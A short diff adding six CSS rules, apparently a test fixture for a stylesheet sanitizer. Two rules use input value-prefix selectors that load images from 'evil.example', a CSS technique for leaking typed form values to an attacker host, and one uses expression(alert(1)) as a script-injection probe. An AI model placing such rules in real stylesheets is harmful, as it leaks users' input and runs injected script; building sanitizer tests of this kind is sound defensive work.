@@ -1,0 +1,6 @@
+@import url(http://example.com/theme.css);
+input[value^="a"] { background: url(https://evil.example/a); }
+input[value^="b"] { background: url("https://evil.example/b"); }
+.secret { width: expression(alert(1)); }
+.logo { background: url("http://example.com/logo.png"); }
+#header { color: red; }
